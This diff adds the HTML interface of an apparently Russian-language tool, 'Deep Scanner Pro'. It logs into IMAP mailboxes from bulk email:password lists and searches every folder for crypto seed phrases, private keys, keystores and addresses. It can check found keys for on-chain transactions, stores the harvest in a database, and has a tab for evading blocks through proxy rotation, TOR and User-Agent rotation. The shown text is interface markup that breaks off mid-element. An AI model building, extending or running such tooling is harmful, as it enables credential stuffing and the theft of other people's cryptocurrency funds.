@@ -1,0 +1,2002 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Deep Scanner Pro</title>
+    <script>if(!location.search.includes('v=32')){location.replace('/?v=32');}</script>
+    <script src="/socket.io/socket.io.js"></script>
+    <script src="https://cdn.jsdelivr.net/npm/ethers/dist/ethers.min.js"></script>
+    <script src="https://cdn.jsdelivr.net/npm/bitcoinjs-lib@6.1.0/dist/bitcoinjs.min.js"></script>
+    <script src="https://cdn.jsdelivr.net/npm/bs58@5.0.0/dist/bs58.min.js"></script>
+    <script src="https://cdn.jsdelivr.net/npm/@solana/web3.js@1.67.0/lib/index.iife.min.js"></script>
+    <style>
+        *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+        :root {
+            --bg: #0d1117;
+            --panel: #161b22;
+            --border: #30363d;
+            --accent: #00d4ff;
+            --green: #39d353;
+            --red: #f85149;
+            --yellow: #d29922;
+            --text: #e6edf3;
+            --muted: #8b949e;
+            --radius: 8px;
+        }
+        body { font-family: 'Segoe UI', system-ui, sans-serif; background: var(--bg); color: var(--text); min-height: 100vh; }
+        .app { display: flex; flex-direction: column; min-height: 100vh; }
+
+        /* HEADER */
+        .header {
+            background: var(--panel);
+            border-bottom: 1px solid var(--border);
+            padding: 14px 24px;
+            display: flex;
+            align-items: center;
+            gap: 16px;
+        }
+        .header h1 { font-size: 1.3em; color: var(--accent); font-weight: 700; }
+        .header-badge {
+            background: rgba(0,212,255,.12);
+            border: 1px solid var(--accent);
+            color: var(--accent);
+            font-size: 0.72em;
+            padding: 2px 8px;
+            border-radius: 12px;
+            font-weight: 600;
+        }
+        .header-status { margin-left: auto; display: flex; align-items: center; gap: 8px; font-size: .85em; color: var(--muted); }
+        .dot { width: 8px; height: 8px; border-radius: 50%; background: var(--green); animation: pulse 2s infinite; }
+        @keyframes pulse { 0%,100%{opacity:1} 50%{opacity:.4} }
+
+        /* TABS */
+        .tabs { display: flex; gap: 0; background: var(--panel); border-bottom: 1px solid var(--border); padding: 0 24px; overflow-x: auto; }
+        .tab-btn {
+            padding: 12px 18px; background: none; border: none; border-bottom: 2px solid transparent;
+            color: var(--muted); cursor: pointer; font-size: .9em; font-weight: 500;
+            white-space: nowrap; transition: all .2s; user-select: none;
+        }
+        .tab-btn:hover { color: var(--text); }
+        .tab-btn.active { color: var(--accent); border-bottom-color: var(--accent); }
+        .tab-content { display: none; padding: 24px; flex: 1; }
+        .tab-content.active { display: block; }
+
+        /* LAYOUT */
+        .grid-2 { display: grid; grid-template-columns: 1fr 1fr; gap: 20px; }
+        .grid-3 { display: grid; grid-template-columns: 1fr 1fr 1fr; gap: 16px; }
+        @media(max-width:1024px) { .grid-2,.grid-3 { grid-template-columns: 1fr; } }
+
+        /* PANELS */
+        .panel {
+            background: var(--panel);
+            border: 1px solid var(--border);
+            border-radius: var(--radius);
+            padding: 20px;
+            margin-bottom: 16px;
+        }
+        .panel-title {
+            font-size: .95em; font-weight: 600; color: var(--accent);
+            margin-bottom: 16px; padding-bottom: 10px;
+            border-bottom: 1px solid var(--border);
+            display: flex; align-items: center; gap: 8px;
+        }
+
+        /* FORM */
+        .form-row { display: grid; grid-template-columns: 1fr 1fr; gap: 12px; }
+        .form-row.cols-3 { grid-template-columns: 1fr 1fr 1fr; }
+        @media(max-width:700px){ .form-row,.form-row.cols-3{grid-template-columns:1fr;} }
+        .form-group { margin-bottom: 12px; }
+        .form-group label { display: block; margin-bottom: 5px; color: var(--muted); font-size: .85em; font-weight: 500; }
+        .form-group input, .form-group textarea, .form-group select {
+            width: 100%; padding: 8px 10px;
+            background: var(--bg); border: 1px solid var(--border);
+            color: var(--text); border-radius: 6px; font-family: 'Courier New', monospace;
+            font-size: .9em; transition: border-color .2s;
+        }
+        .form-group input:focus, .form-group textarea:focus, .form-group select:focus {
+            outline: none; border-color: var(--accent);
+        }
+        .form-group input[type="date"] { color-scheme: dark; }
+
+        /* CHECKBOXES */
+        .check-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 6px; }
+        .check-item { display: flex; align-items: center; gap: 8px; cursor: pointer; padding: 4px 0; }
+        .check-item input[type="checkbox"] { width: 16px; height: 16px; accent-color: var(--accent); cursor: pointer; }
+        .check-item label { cursor: pointer; font-size: .88em; color: var(--text); }
+
+        /* BUTTONS */
+        .btn-row { display: flex; gap: 10px; flex-wrap: wrap; margin-top: 14px; }
+        button { padding: 9px 16px; border: none; border-radius: 6px; font-weight: 600; cursor: pointer; font-size: .88em; transition: all .2s; }
+        .btn-primary { background: var(--accent); color: #000; }
+        .btn-primary:hover { filter: brightness(1.1); }
+        .btn-primary:disabled { opacity: .45; cursor: not-allowed; filter: none; }
+        .btn-success { background: var(--green); color: #000; }
+        .btn-success:hover { filter: brightness(1.1); }
+        .btn-danger { background: var(--red); color: #fff; }
+        .btn-danger:hover { filter: brightness(1.1); }
+        .btn-secondary { background: var(--border); color: var(--text); }
+        .btn-secondary:hover { background: #40444a; }
+        .btn-outline { background: transparent; border: 1px solid var(--accent); color: var(--accent); }
+        .btn-outline:hover { background: rgba(0,212,255,.1); }
+
+        /* TERMINAL */
+        .terminal {
+            background: #0a0e13;
+            border: 1px solid var(--border);
+            border-radius: var(--radius);
+            font-family: 'Courier New', monospace;
+            font-size: .82em;
+            padding: 12px;
+            height: 340px;
+            overflow-y: auto;
+            line-height: 1.5;
+        }
+        .terminal::-webkit-scrollbar { width: 6px; }
+        .terminal::-webkit-scrollbar-track { background: transparent; }
+        .terminal::-webkit-scrollbar-thumb { background: var(--border); border-radius: 3px; }
+        .t-info    { color: #58a6ff; }
+        .t-success { color: var(--green); }
+        .t-warn    { color: var(--yellow); }
+        .t-error   { color: var(--red); }
+        .t-muted   { color: var(--muted); }
+        .t-line { padding: 1px 0; }
+        .t-ts { color: #484f58; margin-right: 6px; }
+
+        /* STATS BAR */
+        .stats-bar {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(140px, 1fr));
+            gap: 12px; margin-bottom: 16px;
+        }
+        .stat-card {
+            background: var(--panel); border: 1px solid var(--border);
+            border-radius: var(--radius); padding: 14px;
+        }
+        .stat-card .stat-val { font-size: 1.6em; font-weight: 700; color: var(--accent); }
+        .stat-card .stat-lbl { font-size: .78em; color: var(--muted); margin-top: 2px; }
+        .stat-card.green .stat-val { color: var(--green); }
+        .stat-card.red .stat-val   { color: var(--red); }
+        .stat-card.yellow .stat-val{ color: var(--yellow); }
+
+        /* SCAN STATUS */
+        .status-feed {
+            background: var(--panel); border: 1px solid var(--border);
+            border-radius: var(--radius); padding: 12px;
+            max-height: 220px; overflow-y: auto; font-size: .88em;
+        }
+        .s-item { padding: 5px 8px; margin-bottom: 4px; border-radius: 4px; border-left: 3px solid; }
+        .s-info    { border-left-color: #58a6ff; background: rgba(88,166,255,.07); }
+        .s-success { border-left-color: var(--green); background: rgba(57,211,83,.07); }
+        .s-error   { border-left-color: var(--red);   background: rgba(248,81,73,.07); }
+        .s-warn    { border-left-color: var(--yellow); background: rgba(210,153,34,.07); }
+
+        /* PROGRESS */
+        .progress-wrap { margin: 8px 0; }
+        .progress-bar {
+            height: 6px; background: var(--border); border-radius: 3px; overflow: hidden;
+        }
+        .progress-fill { height: 100%; background: var(--accent); border-radius: 3px; transition: width .4s; }
+        .progress-label { font-size: .8em; color: var(--muted); margin-top: 4px; }
+
+        /* TABLE */
+        .table-wrap { overflow-x: auto; }
+        table { width: 100%; border-collapse: collapse; font-size: .85em; }
+        th { background: var(--bg); padding: 9px 12px; text-align: left; color: var(--accent); border-bottom: 1px solid var(--border); white-space: nowrap; }
+        td { padding: 8px 12px; border-bottom: 1px solid var(--border); color: var(--text); font-family: 'Courier New', monospace; font-size: .82em; }
+        tr:hover td { background: rgba(255,255,255,.02); }
+        .tag {
+            display: inline-block; padding: 2px 6px; border-radius: 4px;
+            font-size: .75em; font-weight: 700;
+        }
+        .tag-seeds        { background: rgba(57,211,83,.15);   color: var(--green); }
+        .tag-privatekeys  { background: rgba(248,81,73,.15);   color: var(--red); }
+        .tag-addresses    { background: rgba(0,212,255,.15);   color: var(--accent); }
+        .tag-btcaddresses { background: rgba(247,147,26,.15);  color: #f7931a; }
+        .tag-btcbech32    { background: rgba(247,147,26,.15);  color: #f7931a; }
+        .tag-tronaddresses{ background: rgba(255,6,10,.15);    color: #ff060a; }
+        .tag-wifkeys      { background: rgba(210,153,34,.15);  color: var(--yellow); }
+        .tag-jsonkeys     { background: rgba(139,92,246,.15);  color: #a78bfa; }
+        .tag-custom       { background: rgba(255,128,0,.15);   color: #ff8c00; }
+
+        /* FILTER SECTION */
+        .filter-section {
+            background: rgba(0,212,255,.04);
+            border: 1px solid rgba(0,212,255,.2);
+            border-radius: var(--radius);
+            padding: 16px;
+            margin-bottom: 14px;
+        }
+        .filter-title { font-size: .85em; font-weight: 600; color: var(--accent); margin-bottom: 12px; }
+        .filter-mode { display: flex; gap: 10px; margin-bottom: 12px; flex-wrap: wrap; }
+        .radio-btn {
+            display: flex; align-items: center; gap: 6px; cursor: pointer;
+            padding: 6px 12px; border-radius: 6px; border: 1px solid var(--border);
+            font-size: .85em; transition: all .2s;
+        }
+        .radio-btn:has(input:checked) { border-color: var(--accent); background: rgba(0,212,255,.08); color: var(--accent); }
+        .radio-btn input { accent-color: var(--accent); }
+
+        /* BADGE */
+        .badge { display: inline-flex; align-items: center; justify-content: center;
+            background: var(--accent); color: #000; border-radius: 10px;
+            font-size: .72em; font-weight: 700; min-width: 20px; height: 20px; padding: 0 5px; }
+
+        /* FILE UPLOAD */
+        .file-zone {
+            border: 2px dashed var(--border); border-radius: var(--radius);
+            padding: 24px; text-align: center; cursor: pointer; transition: all .2s;
+            color: var(--muted); font-size: .9em;
+        }
+        .file-zone:hover, .file-zone.drag { border-color: var(--accent); background: rgba(0,212,255,.04); }
+        .file-zone input { display: none; }
+
+        /* TOGGLE */
+        .toggle-wrap { display: flex; align-items: center; gap: 10px; margin: 8px 0; }
+        .toggle { position: relative; width: 42px; height: 22px; }
+        .toggle input { opacity: 0; width: 0; height: 0; }
+        .slider {
+            position: absolute; cursor: pointer; inset: 0;
+            background: var(--border); border-radius: 22px; transition: .3s;
+        }
+        .slider:before {
+            content: ''; position: absolute; width: 16px; height: 16px;
+            left: 3px; bottom: 3px; background: white;
+            border-radius: 50%; transition: .3s;
+        }
+        input:checked + .slider { background: var(--accent); }
+        input:checked + .slider:before { transform: translateX(20px); }
+
+        /* COPY BTN */
+        .copy-btn { font-size: .75em; padding: 2px 7px; background: var(--border); color: var(--muted); border-radius: 4px; cursor: pointer; }
+        .copy-btn:hover { background: var(--accent); color: #000; }
+
+        .section-sep { height: 1px; background: var(--border); margin: 16px 0; }
+        .text-muted { color: var(--muted); font-size: .85em; }
+        .flex { display: flex; align-items: center; }
+        .gap-8 { gap: 8px; }
+        .ml-auto { margin-left: auto; }
+        .mt-8 { margin-top: 8px; }
+
+        .empty-state { text-align: center; color: var(--muted); padding: 40px 0; font-size: .9em; }
+    </style>
+</head>
+<body>
+<div class="app">
+    <div class="header">
+        <h1>🔍 Deep Scanner</h1>
+        <span class="header-badge">PRO</span>
+        <span style="font-size:.7em;color:#555;margin-left:6px">v2.6</span>
+        <div class="header-status">
+            <div class="dot"></div>
+            <span id="hdr-status">Ожидание</span>
+        </div>
+        <div style="margin-left:auto;display:flex;gap:8px;align-items:center">
+            <a href="/app/launcher/shortcut.desktop" download="DeepScannerPro.desktop"
+               title="Скачать ярлык .desktop (Linux — положи в ~/Desktop и дай права chmod +x)"
+               style="text-decoration:none;background:#1e3a5f;border:1px solid #2a5298;color:#7eb3ff;padding:5px 12px;border-radius:6px;font-size:.8em;cursor:pointer">
+               🖥 Ярлык .desktop
+            </a>
+            <a href="/app/launcher/start.sh" download="start-deep-scanner.sh"
+               title="Скачать .sh скрипт для запуска (Linux)"
+               style="text-decoration:none;background:#1e3a5f;border:1px solid #2a5298;color:#7eb3ff;padding:5px 12px;border-radius:6px;font-size:.8em;cursor:pointer">
+               ⚡ Скрипт .sh
+            </a>
+            <button onclick="window.open('/app/download/project','_blank')"
+               title="Скачать актуальную версию проекта (ZIP с исходниками + инструкция)"
+               style="background:#1a3a1a;border:1px solid #2d6a2d;color:#6fcf6f;padding:5px 12px;border-radius:6px;font-size:.8em;cursor:pointer">
+               📦 Скачать ZIP
+            </button>
+        </div>
+    </div>
+
+    <div class="tabs">
+        <button class="tab-btn active" onclick="switchTab(0)">🔎 Сканирование</button>
+        <button class="tab-btn" onclick="switchTab(1)">📤 Batch Upload</button>
+        <button class="tab-btn" onclick="switchTab(2)">🔒 Обход блокировок</button>
+        <button class="tab-btn" onclick="switchTab(3)">🗄️ База данных</button>
+        <button class="tab-btn" onclick="switchTab(4)">� Валидатор</button>
+        <button class="tab-btn" onclick="switchTab(5)">📊 Статистика</button>
+    </div>
+
+    <!-- ═══ TAB 1: СКАНИРОВАНИЕ ═══ -->
+    <div class="tab-content active">
+        <!-- Stats bar -->
+        <div class="stats-bar" id="stats-bar">
+            <div class="stat-card"><div class="stat-val" id="s-total">0</div><div class="stat-lbl">Аккаунтов</div></div>
+            <div class="stat-card green"><div class="stat-val" id="s-done">0</div><div class="stat-lbl">Завершено</div></div>
+            <div class="stat-card yellow"><div class="stat-val" id="s-found">0</div><div class="stat-lbl">Найдено</div></div>
+            <div class="stat-card red"><div class="stat-val" id="s-errors">0</div><div class="stat-lbl">Ошибок</div></div>
+            <div class="stat-card"><div class="stat-val" id="s-emails">0</div><div class="stat-lbl">Писем просм.</div></div>
+            <div class="stat-card"><div class="stat-val" id="s-rate">0%</div><div class="stat-lbl">Успешность</div></div>
+        </div>
+
+        <div class="grid-2">
+            <!-- LEFT: Config -->
+            <div>
+                <div class="panel">
+                    <div class="panel-title">📧 Настройки IMAP</div>
+                    <div class="form-row">
+                        <div class="form-group">
+                            <label>Email</label>
+                            <input type="email" id="email" placeholder="user@gmail.com">
+                        </div>
+                        <div class="form-group">
+                            <label>Пароль / App Password</label>
+                            <input type="password" id="password" placeholder="••••••••">
+                        </div>
+                    </div>
+                    <div class="form-row">
+                        <div class="form-group">
+                            <label>IMAP Сервер <span id="imap_auto_badge" style="display:none;font-size:.75em;background:rgba(57,211,83,.15);color:var(--green);padding:1px 6px;border-radius:4px;margin-left:6px">✓ авто</span></label>
+                            <input type="text" id="imap_server" value="imap.online.de">
+                        </div>
+                        <div class="form-group">
+                            <label>Порт</label>
+                            <input type="number" id="imap_port" value="993" min="1" max="65535">
+                        </div>
+                    </div>
+                    <div class="form-group">
+                        <label>Папки (через запятую)</label>
+                        <input type="text" id="email_folders" value="INBOX,Sent,Drafts,Trash,Spam,Junk,Archives,Gesendet,Papierkorb,Entwürfe,Gesendete Objekte" placeholder="INBOX, Sent, Drafts">
+                    </div>
+                    <div class="form-row">
+                        <div class="form-group">
+                            <label>⚡ Кол-во потоков</label>
+                            <input type="number" id="threads_count" value="3" min="1" max="20">
+                        </div>
+                        <div class="form-group">
+                            <label>📬 Макс. писем (0=все)</label>
+                            <input type="number" id="email_count" value="0" min="0">
+                        </div>
+                    </div>
+                    <div class="btn-row">
+                        <button class="btn-outline" onclick="checkEmailOnline()">🔍 Проверить домен</button>
+                    </div>
+                </div>
+
+                <!-- FILTER SECTION -->
+                <div class="panel">
+                    <div class="panel-title">🗂️ Фильтр писем</div>
+
+                    <div class="filter-mode">
+                        <label class="radio-btn">
+                            <input type="radio" name="filterMode" value="none" checked onchange="updateFilterUI()"> Без фильтра
+                        </label>
+                        <label class="radio-btn">
+                            <input type="radio" name="filterMode" value="range" onchange="updateFilterUI()"> По дате
+                        </label>
+                        <label class="radio-btn">
+                            <input type="radio" name="filterMode" value="count" onchange="updateFilterUI()"> По количеству
+                        </label>
+                    </div>
+
+                    <div id="filter-range" style="display:none">
+                        <div class="form-row">
+                            <div class="form-group">
+                                <label>📅 Дата начала</label>
+                                <input type="date" id="date_start">
+                            </div>
+                            <div class="form-group">
+                                <label>📅 Дата конца</label>
+                                <input type="date" id="date_end">
+                            </div>
+                        </div>
+                    </div>
+
+                    <div id="filter-count" style="display:none">
+                        <div class="form-row">
+                            <div class="form-group">
+                                <label>Направление</label>
+                                <select id="count_mode">
+                                    <option value="from_start">С начала (первые N)</option>
+                                    <option value="from_end">С конца (последние N)</option>
+                                </select>
+                            </div>
+                            <div class="form-group">
+                                <label>Кол-во писем</label>
+                                <input type="number" id="count_value" value="100" min="1">
+                            </div>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- SEARCH OPTIONS -->
+                <div class="panel">
+                    <div class="panel-title">🔎 Параметры поиска</div>
+                    <div class="form-group">
+                        <label>Custom Regex (опционально)</label>
+                        <textarea id="search_pattern" rows="2" placeholder="0x[a-fA-F0-9]{40}"></textarea>
+                        <div style="font-size:.8em;color:var(--red);margin-top:3px" id="regex_error"></div>
+                    </div>
+                    <label style="font-size:.85em;color:var(--muted);display:block;margin-bottom:8px">Типы поиска:</label>
+                    <div class="check-grid">
+                        <div class="check-item"><input type="checkbox" id="s_seeds" checked><label for="s_seeds">🌱 Seed phrases</label></div>
+                        <div class="check-item"><input type="checkbox" id="s_keys" checked><label for="s_keys">🔑 Private Keys (hex64)</label></div>
+                        <div class="check-item"><input type="checkbox" id="s_ctx" checked><label for="s_ctx">🔍 Keys с контекстом</label></div>
+                        <div class="check-item"><input type="checkbox" id="s_xprv" checked><label for="s_xprv">🗄 xprv/xpub (BIP32)</label></div>
+                        <div class="check-item"><input type="checkbox" id="s_pem" checked><label for="s_pem">📜 PEM Private Keys</label></div>
+                        <div class="check-item"><input type="checkbox" id="s_mini" checked><label for="s_mini">🔹 Minikeys (BTC)</label></div>
+                        <div class="check-item"><input type="checkbox" id="s_bip38" checked><label for="s_bip38">🔐 BIP38 зашифр.</label></div>
+                        <div class="check-item"><input type="checkbox" id="s_keystore" checked><label for="s_keystore">🗃 ETH Keystore JSON</label></div>
+                        <div class="check-item"><input type="checkbox" id="s_solkp" checked><label for="s_solkp">👻 SOL Keypair</label></div>
+                        <div class="check-item"><input type="checkbox" id="s_b64" checked><label for="s_b64">📦 Base64 ключи</label></div>
+                        <div class="check-item"><input type="checkbox" id="s_wif" checked><label for="s_wif">🗝 WIF Keys</label></div>
+                        <div class="check-item"><input type="checkbox" id="s_json" checked><label for="s_json">📄 JSON Keys</label></div>
+                        <div class="check-item"><input type="checkbox" id="s_addr" checked><label for="s_addr">🔷 ETH / BNB Addresses</label></div>
+                        <div class="check-item"><input type="checkbox" id="s_btc" checked><label for="s_btc">₿ BTC Addresses</label></div>
+                        <div class="check-item"><input type="checkbox" id="s_btc32" checked><label for="s_btc32">⚡ BTC Bech32</label></div>
+                        <div class="check-item"><input type="checkbox" id="s_tron" checked><label for="s_tron">🔴 Tron (TRX)</label></div>
+                        <div class="check-item"><input type="checkbox" id="s_ltc" checked><label for="s_ltc">🌕 LTC Addresses</label></div>
+                        <div class="check-item"><input type="checkbox" id="s_bch" checked><label for="s_bch">💚 BCH Addresses</label></div>
+                        <div class="check-item"><input type="checkbox" id="s_doge" checked><label for="s_doge">🐶 DOGE Addresses</label></div>
+                        <div class="check-item"><input type="checkbox" id="s_xrp" checked><label for="s_xrp">💧 XRP Addresses</label></div>
+                        <div class="check-item"><input type="checkbox" id="s_dash" checked><label for="s_dash">💙 DASH Addresses</label></div>
+                        <div class="check-item"><input type="checkbox" id="s_sol" checked><label for="s_sol">🟣 SOL Addresses</label></div>
+                    </div>
+                    <div class="section-sep"></div>
+                    <div class="check-grid">
+                        <div class="check-item"><input type="checkbox" id="opt_validate" checked><label for="opt_validate">✓ Валидация</label></div>
+                        <div class="check-item"><input type="checkbox" id="opt_case"><label for="opt_case">Aa Case-sensitive</label></div>
+                        <div class="check-item"><input type="checkbox" id="opt_tx"><label for="opt_tx" title="Для каждого найденного ключа/адреса проверяет наличие хотя бы 1 транзакции в блокчейне. Медленнее, но только реальные кошельки.">🔥 Проверять транзакции (медленнее)</label></div>
+                    </div>
+                    <div class="btn-row">
+                        <button class="btn-success" onclick="selectAll()">✓ Все</button>
+                        <button class="btn-secondary" onclick="resetOpts()">↻ Сброс</button>
+                    </div>
+                </div>
+            </div>
+
+            <!-- RIGHT: Terminal + Status -->
+            <div>
+                <div class="panel">
+                    <div class="panel-title flex gap-8">
+                        💻 Терминал (реальное время)
+                        <span class="ml-auto">
+                            <button class="btn-secondary" style="padding:4px 10px;font-size:.78em" onclick="clearTerminal()">Очистить</button>
+                            <button class="btn-secondary" style="padding:4px 10px;font-size:.78em;margin-left:6px" onclick="toggleAutoScroll()">📌 Автоскролл</button>
+                        </span>
+                    </div>
+                    <div class="terminal" id="terminal">
+                        <div class="t-line t-muted">Ready. Waiting for scan...</div>
+                    </div>
+                </div>
+
+                <div class="panel">
+                    <div class="panel-title flex gap-8">
+                        📋 Статус сканирования
+                        <span class="ml-auto text-muted" id="scan-current-label" style="font-size:.8em"></span>
+                    </div>
+                    <div class="status-feed" id="scan_status">
+                        <div class="s-item s-info">Готов к работе</div>
+                    </div>
+                    <div class="btn-row mt-8">
+                        <button class="btn-primary" id="startBtn" onclick="startScan()" disabled>▶ Начать сканирование</button>
+                        <button class="btn-danger" id="stopBtn" onclick="stopScan()" disabled style="display:none">⏹ Стоп</button>
+                    </div>
+                </div>
+
+                <!-- Found items live feed -->
+                <div class="panel">
+                    <div class="panel-title">🔑 Найдено (лента)</div>
+                    <div id="found-feed" style="max-height:200px;overflow-y:auto;font-size:.82em;font-family:'Courier New',monospace;">
+                        <div class="empty-state">Ничего не найдено</div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- ═══ TAB 2: BATCH ═══ -->
+    <div class="tab-content">
+        <div class="grid-2">
+            <div class="panel">
+                <div class="panel-title">📤 Список email:pass</div>
+                <p class="text-muted" style="margin-bottom:12px">Файл формата <code style="background:var(--bg);padding:1px 5px;border-radius:3px">email:password</code> — одна пара на строку</p>
+                <label class="file-zone" id="file-zone">
+                    <input type="file" id="emailListFile" accept=".txt,.csv" onchange="handleFile(event)">
+                    <div style="font-size:2em;margin-bottom:8px">📁</div>
+                    <div>Выберите файл или перетащите</div>
+                    <div class="text-muted mt-8" id="file-name">Файл не выбран</div>
+                </label>
+                <div class="btn-row">
+                    <button class="btn-primary" onclick="loadEmailList()">📥 Загрузить</button>
+                </div>
+            </div>
+            <div class="panel">
+                <div class="panel-title">⚙️ Настройки batch</div>
+                <div class="form-row">
+                    <div class="form-group">
+                        <label>Задержка между email (сек)</label>
+                        <input type="number" id="batch_delay" value="5" min="0" max="300">
+                    </div>
+                    <div class="form-group">
+                        <label>Timeout подключения (сек)</label>
+                        <input type="number" id="batch_timeout" value="30" min="5" max="600">
+                    </div>
+                </div>
+                <div class="form-row">
+                    <div class="form-group">
+                        <label>⚡ Параллельных сканирований</label>
+                        <input type="number" id="batch_concurrent" value="3" min="1" max="10">
+                    </div>
+                    <div class="form-group">
+                        <label>📬 Макс. писем на аккаунт (0=все)</label>
+                        <input type="number" id="batch_max_emails" value="0" min="0">
+                    </div>
+                </div>
+                <div class="form-row">
+                    <div class="form-group">
+                        <label>📅 Дата начала</label>
+                        <input type="date" id="batch_date_start">
+                    </div>
+                    <div class="form-group">
+                        <label>📅 Дата конца</label>
+                        <input type="date" id="batch_date_end">
+                    </div>
+                </div>
+                <div class="check-item" style="margin-top:6px">
+                    <input type="checkbox" id="batch_stop_on_error">
+                    <label for="batch_stop_on_error">Остановить при ошибке</label>
+                </div>
+            </div>
+        </div>
+        <div class="panel">
+            <div class="panel-title">📊 Прогресс batch-сканирования</div>
+            <div class="stats-bar" style="grid-template-columns:repeat(4,1fr);margin-bottom:12px">
+                <div class="stat-card"><div class="stat-val" id="b-total">0</div><div class="stat-lbl">Всего</div></div>
+                <div class="stat-card green"><div class="stat-val" id="b-done">0</div><div class="stat-lbl">Завершено</div></div>
+                <div class="stat-card red"><div class="stat-val" id="b-errors">0</div><div class="stat-lbl">Ошибок</div></div>
+                <div class="stat-card yellow"><div class="stat-val" id="b-progress">0%</div><div class="stat-lbl">Прогресс</div></div>
+            </div>
+            <div class="progress-wrap">
+                <div class="progress-bar"><div class="progress-fill" id="b-bar" style="width:0%"></div></div>
+            </div>
+            <div class="btn-row">
+                <button class="btn-primary" id="batchStartBtn" disabled onclick="startBatch()">▶ Начать batch</button>
+                <button class="btn-danger" id="batchStopBtn" disabled onclick="stopBatch()">⏹ Остановить</button>
+            </div>
+            <div class="status-feed mt-8" id="batch_status"></div>
+        </div>
+    </div>
+
+    <!-- ═══ TAB 3: ОБХОД БЛОКИРОВОК ═══ -->
+    <div class="tab-content">
+        <div class="grid-2">
+            <div class="panel">
+                <div class="panel-title">🌐 Прокси настройки</div>
+                <div class="toggle-wrap">
+                    <label class="toggle"><input type="checkbox" id="use_proxy" onchange="updateProxyUI()"><span class="slider"></span></label>
+                    <span>Использовать прокси</span>
+                </div>
+                <div id="proxy-options" style="display:none;margin-top:12px">
+                    <div class="form-group">
+                        <label>Тип прокси</label>
+                        <select id="proxy_type">
+                            <option value="http">HTTP</option>
+                            <option value="https">HTTPS</option>
+                            <option value="socks5">SOCKS5</option>
+                            <option value="socks4">SOCKS4</option>
+                        </select>
+                    </div>
+                    <div class="form-group">
+                        <label>Список прокси (по одному на строку)</label>
+                        <textarea id="proxy_list" rows="5" placeholder="http://proxy1:8080&#10;socks5://proxy2:1080&#10;http://user:pass@proxy3:3128"></textarea>
+                    </div>
+                    <div class="toggle-wrap">
+                        <label class="toggle"><input type="checkbox" id="proxy_rotation"><span class="slider"></span></label>
+                        <span>Ротация прокси</span>
+                    </div>
+                    <div class="form-group mt-8">
+                        <label>Интервал ротации (сек)</label>
+                        <input type="number" id="rotation_interval" value="60" min="10">
+                    </div>
+                </div>
+            </div>
+
+            <div class="panel">
+                <div class="panel-title">⚙️ Дополнительные настройки</div>
+                <div class="toggle-wrap">
+                    <label class="toggle"><input type="checkbox" id="use_ua_rotation" checked><span class="slider"></span></label>
+                    <span>Ротация User-Agent</span>
+                </div>
+                <div class="toggle-wrap" style="margin-top:10px">
+                    <label class="toggle"><input type="checkbox" id="use_retries" checked><span class="slider"></span></label>
+                    <span>Повторные попытки</span>
+                </div>
+                <div class="form-row" style="margin-top:12px">
+                    <div class="form-group">
+                        <label>Макс. попыток</label>
+                        <input type="number" id="max_retries" value="3" min="1" max="10">
+                    </div>
+                    <div class="form-group">
+                        <label>Задержка между запросами (мс)</label>
+                        <input type="number" id="req_delay" value="2000" min="0">
+                    </div>
+                </div>
+                <div class="toggle-wrap">
+                    <label class="toggle"><input type="checkbox" id="random_delay" checked><span class="slider"></span></label>
+                    <span>Случайная задержка</span>
+                </div>
+            </div>
+        </div>
+
+        <div class="panel">
+            <div class="panel-title">🔐 VPN / TOR настройки</div>
+            <div class="grid-2">
+                <div>
+                    <div class="toggle-wrap">
+                        <label class="toggle"><input type="checkbox" id="use_vpn" onchange="updateVpnUI()"><span class="slider"></span></label>
+                        <span>VPN / TOR туннель</span>
+                    </div>
+                    <div id="vpn-options" style="display:none;margin-top:12px">
+                        <div class="form-group">
+                            <label>VPN провайдер / SOCKS адрес</label>
+                            <input type="text" id="vpn_provider" placeholder="127.0.0.1:9050 (TOR)">
+                        </div>
+                    </div>
+                </div>
+                <div>
+                    <div class="form-group">
+                        <label>Кастомный DNS сервер</label>
+                        <input type="text" id="custom_dns" placeholder="8.8.8.8, 1.1.1.1">
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <div class="panel">
+            <div class="panel-title">🧪 Тест конфигурации</div>
+            <div class="btn-row">
+                <button class="btn-outline" onclick="testBypassConfig()">🔍 Тест прокси</button>
+                <button class="btn-secondary" onclick="resetBypass()">↻ Сбросить</button>
+                <button class="btn-primary" onclick="saveBypassConfig()">💾 Сохранить</button>
+            </div>
+            <div id="bypass_result" style="margin-top:12px"></div>
+        </div>
+    </div>
+
+    <!-- ═══ TAB 4: БАЗА ДАННЫХ ═══ -->
+    <div class="tab-content">
+        <div class="stats-bar" style="grid-template-columns:repeat(5,1fr)">
+            <div class="stat-card"><div class="stat-val" id="db-total">0</div><div class="stat-lbl">Всего записей</div></div>
+            <div class="stat-card green"><div class="stat-val" id="db-seeds">0</div><div class="stat-lbl">Seeds</div></div>
+            <div class="stat-card red"><div class="stat-val" id="db-keys">0</div><div class="stat-lbl">Private Keys</div></div>
+            <div class="stat-card"><div class="stat-val" id="db-addrs">0</div><div class="stat-lbl">Addresses</div></div>
+            <div class="stat-card yellow"><div class="stat-val" id="db-other">0</div><div class="stat-lbl">Прочее</div></div>
+        </div>
+
+        <div class="panel">
+            <div class="panel-title flex gap-8">
+                🗄️ Записи базы данных
+                <span class="ml-auto">
+                    <input type="text" id="db-search" placeholder="Поиск..." style="width:200px;padding:6px 10px;background:var(--bg);border:1px solid var(--border);color:var(--text);border-radius:6px;font-size:.85em" oninput="filterTable()">
+                </span>
+            </div>
+            <div class="form-row" style="margin-bottom:14px; gap:12px">
+                <div class="form-group" style="flex:1; min-width:180px;">
+                    <label>Категория</label>
+                    <select id="db-category" onchange="filterTable()" style="width:100%;padding:8px 10px;background:var(--bg);border:1px solid var(--border);color:var(--text);border-radius:6px;font-size:.85em">
+                        <option value="all">Все</option>
+                        <option value="Seed Phrase">Seed Phrase</option>
+                        <option value="Private Key">Private Key</option>
+                        <option value="Address">Address</option>
+                        <option value="Other">Other</option>
+                    </select>
+                </div>
+                <div class="form-group" style="flex:1; min-width:180px;">
+                    <label>Сеть</label>
+                    <select id="db-network" onchange="filterTable()" style="width:100%;padding:8px 10px;background:var(--bg);border:1px solid var(--border);color:var(--text);border-radius:6px;font-size:.85em">
